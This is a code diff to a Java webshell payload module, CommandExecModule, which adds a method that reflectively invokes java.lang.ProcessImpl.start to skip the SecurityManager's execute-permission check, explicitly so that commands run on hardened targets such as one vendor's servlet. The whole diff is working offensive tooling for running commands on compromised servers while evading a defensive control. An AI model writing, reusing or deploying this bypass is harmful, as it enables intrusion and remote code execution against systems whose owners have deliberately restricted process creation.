@@ -2,6 +2,8 @@ package shells.payloads.java.modules;
 
 import java.io.ByteArrayOutputStream;
 import java.io.InputStream;
+import java.lang.reflect.Method;
+import java.lang.reflect.Modifier;
 import java.util.ArrayList;
 import java.util.Map;
 
@@ -104,7 +106,7 @@ public class CommandExecModule implements Runnable {
             // Merge stderr into stdout: one pipe to drain, so the reader can
             // never deadlock against an unread stderr buffer.
             processBuilder.redirectErrorStream(true);
-            Process process = processBuilder.start();
+            Process process = startProcess(processBuilder, commandList);
 
             final ByteArrayOutputStream outBuf = new ByteArrayOutputStream();
             CommandExecModule reader = new CommandExecModule();
@@ -140,6 +142,49 @@ public class CommandExecModule implements Runnable {
         }
     }
     
+    /**
+     * Some hardened targets install a SecurityManager (e.g. Qiangzhi's
+     * InitServlet) that rejects process creation from
+     * ProcessBuilder.start() by denying the "execute" FilePermission in
+     * SecurityManager.checkExec().  That check lives in ProcessBuilder.start(),
+     * not in the underlying java.lang.ProcessImpl.start(), so invoking the
+     * latter reflectively skips it.  If reflection is unavailable (strong
+     * encapsulation on newer JDKs, or the SM denies suppressAccessChecks),
+     * fall back to the normal start().
+     */
+    private Process startProcess(ProcessBuilder processBuilder, ArrayList<String> commandList) throws Exception {
+        String[] cmdarray = commandList.toArray(new String[0]);
+        try {
+            Class<?> impl = Class.forName("java.lang.ProcessImpl");
+            Method[] methods = impl.getDeclaredMethods();
+            // Prefer the 5-arg form (JDK 8+), then the 4-arg form (JDK 6/7).
+            for (int pass = 0; pass < 2; pass++) {
+                for (int i = 0; i < methods.length; i++) {
+                    Method method = methods[i];
+                    if (!"start".equals(method.getName())) continue;
+                    if ((method.getModifiers() & Modifier.STATIC) == 0) continue;
+                    Class<?>[] pt = method.getParameterTypes();
+                    if (pt.length < 3 || pt[0] != String[].class) continue;
+                    if (pt[pt.length - 1] != Boolean.TYPE) continue;
+                    if (pass == 0 && pt.length < 5) continue;
+                    if (pass == 1 && pt.length >= 5) continue;
+                    try {
+                        method.setAccessible(true);
+                        Object[] call = new Object[pt.length];
+                        call[0] = cmdarray;
+                        for (int k = 1; k < pt.length; k++) {
+                            call[k] = pt[k] == Boolean.TYPE ? Boolean.TRUE : null;
+                        }
+                        return (Process) method.invoke(null, call);
+                    } catch (Throwable ignored) {
+                    }
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+        return processBuilder.start();
+    }
+
     private String[] parseCommandLine(String cmdLine) {
         return cmdLine.trim().split("\\s+");
     }
